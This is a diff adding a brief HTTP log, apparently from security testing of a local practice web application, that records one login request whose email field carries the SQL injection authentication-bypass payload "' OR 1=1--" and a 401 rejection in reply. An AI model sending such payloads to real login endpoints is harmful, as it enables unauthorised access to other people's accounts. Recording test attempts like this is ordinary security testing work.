@@ -1,0 +1,15 @@
+# 2026-11-26T09:30:13.547484+00:00  target=http://127.0.0.1:4280
+# SQLi auth bypass payload in email field
+> POST http://127.0.0.1:4280/rest/user/login
+> User-Agent: python-requests/2.34.2
+> Accept-Encoding: gzip, deflate
+> Accept: */*
+> Connection: keep-alive
+> Content-Length: 49
+> Content-Type: application/json
+>
+{"email": "' OR 1=1--", "password": "RGR-marker"}
+
+< HTTP 401  (0.085s)
+<
+Invalid email or password.
